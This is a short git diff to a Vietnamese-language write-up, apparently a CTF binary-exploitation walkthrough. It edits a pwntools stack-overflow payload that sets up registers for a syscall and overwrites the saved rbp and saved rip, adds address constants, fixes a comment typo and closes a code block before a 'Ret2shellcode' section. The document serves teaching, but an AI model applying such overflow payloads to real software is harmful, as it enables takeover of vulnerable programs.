@@ -1006,6 +1006,10 @@ Thiết lập thanh ghi và gọi syscall:
 <img width="530" height="212" alt="Screenshot 2026-12-26 135345" src="https://github.com/user-attachments/assets/b2894b81-80f2-4a5e-83b8-0c3a7b4fc0cb" />
 
 ```py
+page=0x401000
+
+pos=0x401400
+
 payload=b'a'*0x34
 payload+=p64(0x0a)	# ax
 
@@ -1021,9 +1025,9 @@ payload+=p64(page)    # rdi
 payload=payload.ljust(0x100,b'a')
 payload+=p64(pos+0x100)  #saved rbp
 
-payload+=p64(exe.sym['_start']+4)  #saevd rip
+payload+=p64(exe.sym['_start']+4)  #saved rip
 
 p.send(payload)
-
+```
 
 ### 2. Ret2shellcode
